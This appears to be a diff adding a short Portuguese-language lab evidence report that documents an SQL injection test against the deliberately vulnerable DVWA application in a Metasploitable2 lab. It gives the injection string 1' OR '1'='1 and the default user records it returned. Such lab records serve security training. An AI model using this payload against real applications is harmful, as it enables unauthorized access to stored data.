@@ -1,0 +1,23 @@
+PROJETO MEDUSA - EVIDENCIA SQL INJECTION
+
+Aplicacao: DVWA 1.0.7
+Alvo: 192.168.56.102
+Nivel de seguranca: LOW
+
+Entrada utilizada:
+1' OR '1'='1
+
+Resultado:
+Foram retornados cinco registros:
+1 - admin / admin
+2 - Gordon / Brown
+3 - Hack / Me
+4 - Pablo / Picasso
+5 - Bob / Smith
+
+Conclusao:
+SQL Injection confirmada.
+A consulta permite manipular a condicao logica
+e retornar multiplos registros.
+
+Ambiente: laboratorio Metasploitable2.
